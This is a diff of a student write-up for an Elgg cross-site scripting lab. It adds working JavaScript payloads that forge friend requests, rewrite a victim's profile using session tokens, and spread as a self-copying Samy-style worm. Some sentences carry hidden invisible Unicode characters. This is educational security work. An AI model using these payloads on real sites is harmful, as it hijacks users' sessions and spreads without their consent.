@@ -81,8 +81,9 @@ By inspecting it, it is understandable that:
   * `elgg_token`
 
   The friend request was done with account Boby adding Samy as a friend, so the value `friend=59`, is the friend code for Samy.
-
-`<script type = "text/javascript">
+  
+```html
+<script type = "text/javascript">
    window.onload = function() {
    var Ajax=null;
 
@@ -93,13 +94,14 @@ By inspecting it, it is understandable that:
    var sendurl = "/action/friends/add?friend=59"+ts+token+ts+token;
 
    //Create and send Ajax request to add friend
-   Ajax=new XMLHttpRequest();
-   Ajax.open("GET", sendurl, true);
-   Ajax.send();
-   }
-</script>`
+   Ajax=new XMLHttpRequest();   
+   Ajax.open("GET", sendurl, true);   
+   Ajax.send();   
+   }   
+</script>
+```
 
-The script is placed in the "About me" field in Samy's profile page (using the "text mode": "Edit HTML").
+The script is placed in the "About Me" field in Samy's profile page (using the "text mode": "Edit HTML").
 
 Then, using Alice's profile (without any friends), and visiting the profile page of Samy, Samy is added as a friend of Alice.
 
@@ -110,9 +112,9 @@ Then, using Alice's profile (without any friends), and visiting the profile page
 2. The "editor mode", for the field "About me", adds extra HTML code to the
 text typed into the field, precisely keeps what is written in a HTML `<p>` element. If only this mode was available, the script would have been treated as text, since is in the `<p>` element and would be shown in the Samy's profile page, and not executed.
 
-## Task5: Modifying the Victim’s Profile
+## Task 5: Modifying the Victim’s Profile
 
-The objective of this task is to modify the victim’s profile when the victim visits Samy’s page; specifically the victim’s "AboutMe" field.
+The objective of this task is to modify the victim’s profile when the victim visits Samy’s page; specifically the victim’s "About Me" field.
 
 The first step is to analyze the traffic generated for a Edit profile request, the handling is done with a `POST` request:
 
@@ -120,28 +122,133 @@ The first step is to analyze the traffic generated for a Edit profile request, t
 
 In order to perform the task, the script is:
 
-`<script type="text/javascript">
-window.onload = function(){
-  //JavaScript code to access user name,user guid, Time Stamp __elgg_ts
-  //and Security Token __elgg_token
-  var userName="&name="+elgg.session.user.name;
-  var guid="&guid="+elgg.session.user.guid;
-  var ts="&__elgg_ts="+elgg.security.token.__elgg_ts;
-  var token="&__elgg_token="+elgg.security.token.__elgg_token;
-  //Construct the content of your url.
-  var content=userName+guid+ts+token+"&description=I<3Samy";
-  var samyGuid=59;
-  var sendurl="action/profile/edit";
-  if(elgg.session.user.guid!=samyGuid)
-  {
-    //Create and send Ajax request to modify profile
-    var Ajax=null;
-    Ajax=new XMLHttpRequest();
-    Ajax.open("POST",sendurl,true);
-    Ajax.setRequestHeader("Content-Type",
-                          "application/x-www-form-urlencoded");
-    Ajax.send(content);
-  }
-}
-</script>`
+```html
+<script type="text/javascript">
+ window.onload = function(){
+   //JavaScript code to access user name,user guid, Time Stamp __elgg_ts
+   //and Security Token __elgg_token
+   var userName="&name="+elgg.session.user.name;  
+   var guid="&guid="+elgg.session.user.guid;  
+   var ts="&__elgg_ts="+elgg.security.token.__elgg_ts;  
+   var token="&__elgg_token="+elgg.security.token.__elgg_token;
+   
+   //Construct the content of your url.  
+   var content=userName+guid+ts+token+"&description=I%26lt%3B3Samy"; 
+   
+   var samyGuid=59;  
+   
+   var sendurl="/action/profile/edit";  
+   
+   if(elgg.session.user.guid!=samyGuid)  
+   {  
+     //Create and send Ajax request to modify profile    
+     var Ajax=null;    
+     Ajax=new XMLHttpRequest();    
+     Ajax.open("POST",sendurl,true);    
+     Ajax.setRequestHeader("Content-Type",    
+                           "application/x-www-form-urlencoded");                          
+     Ajax.send(content);    
+   }  
+ }
+</script>
+```
+
+Compared to the previous task, the script changes accordinlgy from `GET` to `POST` request with a `Content-Type: application/x-www-form-urlencoded`.
+It also adds: `userName`, `guid` and `description` in the request body. 
+
+Those new parameters are observed in the HTTP request previously analyzed.
+
+It also adds an `if (elgg.session.user.guid != samyGuid)` check so that Samy's own profile is not overwritten when he views it.
+
+After visiting same personal page with another account, Alice, the "About Me" field of Alice was successfully changed:
+
+![Task 5-2](imgs/task5.2.png)
+
+### Task questions
+3. Removing `if(elgg.session.user.guid!=samyGuid)` makes the script be executed also when Samy visits its own profile page. As a result, Samy's description field would be overwritten with plain text (`I<3Samy`), erasing the malicious `<script>` payload and stopping the attack from affecting any future visitors.
+
+## Task 6: Writing a Self-Propagating XSS Worm
+
+In this task, the self-propagation of the malicious JavaScript has to be obtained, exactly like the Samy Worm.
+
+This type of Javascript code is called _self-propagating cross-site scripting worm_.
+
+To achieve self-propagation, when the malicious JavaScript modifies the victim’s profile, it should copy itself to the victim’s profile.
+
+Between the two possible approaches given by the guide, the **DOM Approach** was used.
+
+```html
+<script type="text/javascript" id="worm">
+ window.onload = function(){
+   var userName="&name="+elgg.session.user.name;  
+   var guid="&guid="+elgg.session.user.guid;  
+   var ts="&__elgg_ts="+elgg.security.token.__elgg_ts;  
+   var token="&__elgg_token="+elgg.security.token.__elgg_token;
+
+   //GET
+   var sendurl1 = "/action/friends/add?friend=59"+ts+token+ts+token;
+
+   //DOM Approach
+   var headerTag = "<script id=\"worm\" type=\"text/javascript\">";
+   var jsCode = document.getElementById("worm").innerHTML;
+   var tailTag = "</" + "script>";
+   
+   var wormCode = encodeURIComponent(headerTag + jsCode + tailTag);
+
+   //POST 
+   var content=userName+guid+ts+token+"&description=I%26lt%3B3Samy"+wormCode; 
+   
+   var samyGuid=59;  
+   
+   var sendurl2="/action/profile/edit";  
+   
+   if(elgg.session.user.guid!=samyGuid)  
+   {  
+     var Ajax1=null;
+     Ajax1=new XMLHttpRequest();
+     Ajax1.open("GET", sendurl1, true);
+     Ajax1.send();
+
+     var Ajax2=null;
+     Ajax2=new XMLHttpRequest();    
+     Ajax2.open("POST",sendurl2,true);    
+     Ajax2.setRequestHeader("Content-Type",    
+                           "application/x-www-form-urlencoded");                          
+     Ajax2.send(content);    
+   }  
+ }
+</script>
+```
+
+This script creates a self-propagating XSS worm that,​ upon opening the profile,︎ clones itself employing DOM APIs (innerHTML). 
+If the current user is not the attacker (Samy), the code asynchronously sends a GET request to add it as a friend and a POST request to overwrite the victim’s “About Me” field with an encoded copy of the worm.⁬ 
+In this way,⁣ the modified profile becomes a new infection vector,﻿ propagating the attack chain to anybody who visits it subsequently.︉
+
+To verify the functioning of the worm, all the description / friends of users different than Samy were removed, then the following steps were followed:
+
+1. Alice visits Samy
+
+![Task 6-1](imgs/task6.1.png)
+
+![Task 6-2](imgs/task6.2.png)
+
+2. Boby visits Alice
+
+![Task 6-3](imgs/task6.3.png)
+
+![Task 6-4](imgs/task6.4.png)
+
+The worm successfully propagated.
+
+## Results
+
+This lab activity showed an example of Stored-XSS: the attack didn't required the click on any link, but it's saved in the database of the application, the scripts were saved in fields of the profile page of the user ("Brief Description" / "About Me") and when a user views the affected page, the server returns the script, which the browser runs automatically.⁡
+
+Since the malicious payload is injected and served from Elgg’s legitimate domain (www.seed-server.com), the browser considers it trustworthy and executes it with Elgg’s origin.﻿ This grants the script full access to the DOM,‎ cookies, and session tokens of the victim, bypassing the SOP.
+
+The lab showed another property of XSS: the "two-way": XSS script can both send forged requests (a GET to add a friend and a POST to modify the profile) and read the page's response or data used for reading the tokens `__elgg_ts` and `__elgg_token`.
+
+The fact that this lab was based on a real-life attack (Samy Worm) made the completion of the lab more engaging, giving an example of the severity of XSS. 
+
+
 
